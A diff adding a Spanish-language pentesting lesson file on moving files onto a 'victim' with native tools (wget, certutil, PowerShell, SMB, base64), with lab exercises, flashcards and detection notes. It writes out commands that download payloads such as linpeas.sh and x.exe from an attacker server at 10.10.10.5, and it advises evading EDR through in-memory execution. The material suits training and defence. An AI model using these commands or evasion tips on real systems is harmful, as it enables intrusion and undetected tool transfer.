@@ -1,0 +1,45 @@
+{
+ "t": "Transferir archivos y trabajar sin herramientas",
+ "why": "Muchas veces no puedes instalar nada en la víctima ni subir binarios. Mover ficheros con lo que ya trae el sistema (living off the land) es una habilidad diaria del pentester.",
+ "min": 60,
+ "kind": "practicar",
+ "lesson": "```flow\nServidor en Kali -> Descarga desde la víctima -> O: subida hacia Kali\n```\n\nLa idea de **living off the land**: usar binarios legítimos del sistema (LOLBAS en Windows, utilidades estándar en Linux) para transferir, así levantas menos sospechas que subiendo herramientas.\n\n| Dirección | Linux | Windows |\n|---|---|---|\n| Descargar | `wget`, `curl` | `certutil`, PowerShell |\n| Servir desde Kali | `python3 -m http.server` | igual |\n| Por SMB | `smbclient` | `copy \\\\IP\\share` |\n| Base64 copy-paste | `base64` | `certutil -encode` |\n\n- Monta un servidor HTTP en Kali y descarga desde la víctima.\n- Si no hay red de salida, base64 por la propia shell mueve ficheros pequeños.\n- impacket-smbserver da un recurso SMB rápido para Windows.\n\n```bash\n# En Kali: servir el directorio actual\n$ python3 -m http.server 8000\n# En la víctima Linux:\n$ wget http://10.10.10.5:8000/linpeas.sh\n# En la víctima Windows (binario LOLBAS):\nC:\\> certutil -urlcache -split -f http://10.10.10.5:8000/x.exe x.exe\n```\n\n> [!warning] Error típico: subir siempre tus binarios. Dejas artefactos en disco que el EDR analiza. Prefiere binarios nativos y, si puedes, trabaja en memoria.",
+ "deep": [
+  "LOLBAS cataloga binarios firmados de Windows (certutil, bitsadmin, mshta) usados para descargar o ejecutar; al estar firmados por Microsoft, evaden listas blancas de aplicaciones.",
+  "certutil -urlcache descarga desde la web pese a ser una utilidad de certificados; es un abuso clásico que hoy muchos EDR vigilan precisamente por eso.",
+  "Transferir por base64 a través de la propia shell sirve cuando no hay conectividad de red extra: copias la salida, la pegas y la decodificas; solo práctico para ficheros pequeños.",
+  "Cada fichero que dejas en disco es un artefacto forense y una muestra para el antivirus; los operadores avanzados prefieren ejecución en memoria para no tocar el disco (ATT&CK T1105 Ingress Tool Transfer).",
+  "impacket-smbserver levanta un SMB en segundos y Windows lo trata como un recurso de red normal, lo que facilita copiar sin HTTP; pero genera tráfico SMB saliente visible.",
+  "En entrevistas preguntan 'cómo transferirías un fichero sin herramientas': la respuesta buena enumera varias vías (HTTP, SMB, base64, nc) según lo que permita el entorno.",
+  "Detección: descargas con certutil/bitsadmin, un python http.server en una IP interna o tráfico SMB hacia una máquina no-servidor son señales que un SOC con Sysmon (ID 1 y 3) correla."
+ ],
+ "res": ["lolbas", "gtfobins"],
+ "predict": "Estás en una víctima Windows sin poder instalar nada. ¿Con qué binario nativo del sistema descargarías un fichero desde tu servidor HTTP?",
+ "do": [
+  "Levanta un servidor HTTP en Kali con `python3 -m http.server 8000` y confirma que sirve el directorio.",
+  "Desde tu VM Linux de laboratorio, descarga un fichero con `wget` y con `curl`, hasta tenerlo en la víctima por ambas vías.",
+  "Desde tu VM Windows, descarga un fichero usando un binario LOLBAS (certutil o PowerShell), hasta lograrlo.",
+  "Monta un recurso SMB (p. ej. con impacket-smbserver) y copia un fichero a Windows por SMB, hasta confirmarlo.",
+  "Transfiere un fichero pequeño por base64 a través de la propia shell, sin red extra, hasta reconstruirlo íntegro en el destino.",
+  "Consulta en LOLBAS y GTFOBins un binario de transferencia y anota por qué está catalogado, hasta entender el abuso.",
+  "Escribe una nota con las 4 formas de transferir que probaste, cuándo usar cada una y qué rastro deja cada técnica."
+ ],
+ "check": [
+  "Transferí ficheros en ambos sentidos con al menos cuatro técnicas distintas",
+  "Usé un binario nativo (LOLBAS/GTFOBins) sin subir herramientas propias",
+  "Reconstruí un fichero íntegro por base64 sin red adicional",
+  "Mi nota indica cuándo usar cada técnica y qué rastro deja"
+ ],
+ "explain": "Explica qué es 'living off the land' y por qué usar binarios nativos del sistema levanta menos sospechas que subir tus propias herramientas.",
+ "cards": [
+  ["¿Qué es 'living off the land'?", "Usar binarios legítimos del sistema para operar, en vez de subir herramientas propias que levantan sospechas."],
+  ["¿Qué es LOLBAS?", "Un catálogo de binarios firmados de Windows que se abusan para descargar o ejecutar código."],
+  ["¿Cómo sirves ficheros desde Kali rápidamente?", "Levantando un servidor HTTP con python3 -m http.server en un puerto."],
+  ["¿Por qué certutil sirve para descargar?", "Pese a ser una utilidad de certificados, admite descargar desde una URL, un abuso clásico."],
+  ["¿Cuándo usas transferencia por base64?", "Cuando no hay conectividad de red extra; copias y decodificas la salida por la propia shell, solo para ficheros pequeños."],
+  ["¿Por qué evitar dejar binarios en disco?", "Cada fichero es un artefacto forense y una muestra que el antivirus puede analizar."],
+  ["¿Qué técnica de ATT&CK cubre transferir herramientas?", "Ingress Tool Transfer (T1105)."],
+  ["¿Cómo detecta un SOC estas transferencias?", "Correla descargas con certutil/bitsadmin, servidores HTTP internos y tráfico SMB hacia máquinas que no son servidores."]
+ ],
+ "tpl": "13-laboratorio-write-up"
+}
